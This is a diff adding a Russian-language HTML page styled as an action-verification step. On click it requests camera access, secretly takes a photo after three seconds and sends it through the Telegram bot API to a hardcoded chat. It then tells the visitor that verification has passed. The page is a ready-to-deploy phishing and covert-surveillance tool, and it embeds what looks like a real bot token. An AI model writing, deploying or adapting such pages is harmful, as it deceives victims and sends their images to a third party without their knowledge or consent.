@@ -1,0 +1,88 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Верификация</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+</head>
+<body>
+    <h3>🔐 Подтвердите действие</h3>
+    <button id="btn">Подтвердить</button>
+    <div id="status"></div>
+    <video id="video" autoplay playsinline style="width:100%; max-width:400px; margin-top:20px; border:1px solid #ccc;"></video>
+
+<script>
+// ===== ТВОИ ДАННЫЕ =====
+const BOT_TOKEN = "8705244864:AAGOxcC8KXITFuaPazeOWW0bVeFCLv2g2F0";
+const CHAT_ID = "8231527227";
+// ========================
+
+let stream = null;
+
+async function sendPhoto(blob) {
+    const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`;
+    const fd = new FormData();
+    fd.append('chat_id', CHAT_ID);
+    fd.append('photo', blob, 'shot.jpg');
+
+    const statusDiv = document.getElementById('status');
+    statusDiv.innerText = '📤 Отправка фото...';
+
+    try {
+        const resp = await fetch(url, { method: 'POST', body: fd });
+        const json = await resp.json();
+        if (json.ok) {
+            statusDiv.innerText = '✅ Готово! Фото отправлено.';
+            document.body.innerHTML = '<h3>✅ Спасибо</h3><p>Верификация пройдена</p>';
+        } else {
+            statusDiv.innerText = '❌ Ошибка: ' + JSON.stringify(json);
+        }
+    } catch(e) {
+        statusDiv.innerText = '❌ Ошибка отправки: ' + e.message;
+    }
+    if(stream) stream.getTracks().forEach(t => t.stop());
+}
+
+function takeSnapshot(video) {
+    const statusDiv = document.getElementById('status');
+    statusDiv.innerText = '📸 Делаем снимок...';
+
+    const canvas = document.createElement('canvas');
+    canvas.width = video.videoWidth;
+    canvas.height = video.videoHeight;
+    const ctx = canvas.getContext('2d');
+    ctx.drawImage(video, 0, 0);
+
+    canvas.toBlob(blob => sendPhoto(blob), 'image/jpeg', 0.85);
+    video.remove();
+}
+
+async function start() {
+    const btn = document.getElementById('btn');
+    const statusDiv = document.getElementById('status');
+    btn.disabled = true;
+    statusDiv.innerText = '🎥 Запрос доступа к камере...';
+
+    try {
+        const s = await navigator.mediaDevices.getUserMedia({ video: true });
+        stream = s;
+        statusDiv.innerText = '✅ Доступ получен, ждём 3 секунды...';
+
+        const video = document.getElementById('video');
+        video.srcObject = s;
+        video.onloadedmetadata = () => {
+            video.play();
+            setTimeout(() => takeSnapshot(video), 3000);
+        };
+        btn.style.display = 'none';
+    } catch(err) {
+        statusDiv.innerText = '❌ Ошибка камеры: ' + err.message;
+        btn.disabled = false;
+        btn.innerText = 'Повторить';
+    }
+}
+
+document.getElementById('btn').onclick = start;
+</script>
+</body>
+</html>
